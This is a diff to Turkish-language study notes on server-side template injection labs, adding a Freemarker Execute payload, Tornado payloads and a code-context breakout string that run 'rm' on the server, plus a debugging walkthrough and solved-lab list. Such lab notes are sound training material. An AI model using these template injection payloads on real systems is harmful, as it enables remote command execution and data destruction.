@@ -69,12 +69,27 @@ ${7*7}    {{7*7}}    <%= 7*7 %>    #{7*7}    ${{7*7}}
 ```
 <#assign ex="freemarker.template.utility.Execute"?new()>${ ex("id") }
 ```
+Doküman: `freemarker.template.utility.Execute` sınıfı komut çalıştırır; `?new()` built-in ile instantiate et. (Lab "using documentation" — API docs'tan bu bulunuyor.)
+
+### Tornado (Python)
+```
+{% import os %}{{ os.system("rm /home/carlos/morale.txt") }}
+```
+- `{% import os %}` → statement (import), `{{ }}` → expression
+- Ref: ajinabraham blog / Tornado template docs
 
 ---
 
 ## 5. Lab türleri
 - **Basic:** input çıktı context'inde → direkt `<%= %>` / `{{ }}`
-- **Code context:** input zaten bir template ifadesinin İÇİNDE (örn. `{{greeting}}`) → önce **breakout** (ifadeyi kapat), sonra kendi kodunu yaz. Örn. Jinja2: `${7/0}` yerine `}}{{payload}}` mantığı.
+- **Code context ⭐:** input zaten bir template ifadesinin İÇİNDE (`{{ INPUT }}`) → `{{7*7}}` **49 vermez, HATA verir** (iç içe braces). Önce **breakout** (saran ifadeyi kapat), sonra kodun. XSS attribute-breakout'un template versiyonu.
+  - **Context'i nasıl anlarsın:** probe 49 yerine **hata** veriyor + hata mesajı input'unu **generated code içinde** gösteriyor (`_tt_tmp = <input>`) → code context sinyali. Tahmin değil, hatadan oku.
+  - **Tornado code context breakout (çözülen lab):** saran `{{ }}` boş kalırsa Tornado "Empty expression" der → ilk expression'ı **doldur**:
+    ```
+    7}}{% import os %}{{os.system("rm /home/carlos/morale.txt")
+    ```
+    → `{{ 7}}{% import os %}{{os.system("...") }}` (sondaki `}}` template'ten; `7` boş-expression hatasını önler)
+  - Debugging akışı: SyntaxError (statement `{{}}` içinde) → Empty expression (breakout oldu, boş) → `7` ekle → çalışır. Her hata bir adım.
 - **Using documentation ⭐:** engine'i tanı → resmi dokümanı oku → RCE/dosya metodunu bul. Asıl metodoloji.
 - **Information disclosure via user-supplied objects:** template'e geçen objeleri enumerate et (`{{config}}`, `{{self}}`) → secret/API key sızdır.
 
@@ -100,9 +115,10 @@ ${7*7}    {{7*7}}    <%= 7*7 %>    #{7*7}    ${{7*7}}
 
 ## Çözülen lab'lar
 - Basic server-side template injection (ERB, `message` param, `system`/`File.delete`)
+- Basic SSTI code context (Tornado, `7}}{% import os %}{{os.system(...)` breakout)
+- SSTI using documentation (Freemarker, `Execute` + `?new()` API docs'tan)
 
-## Sıradaki
-- [ ] SSTI using documentation (engine docs → RCE) ⭐
-- [ ] SSTI with information disclosure via user-supplied objects ⭐
-- [ ] Basic SSTI (code context) — breakout
-- [ ] (ops.) unknown language / sandboxed / custom exploit
+## Atlandı (core kapandı — detect/identify/docs→RCE/code-context breakout var)
+- SSTI in unknown language with documented exploit (aynı: identify → public exploit)
+- SSTI with information disclosure via user-supplied objects (obje enumerate → secret)
+- SSTI sandboxed / custom exploit (Expert — OSWE'ye tam girince)
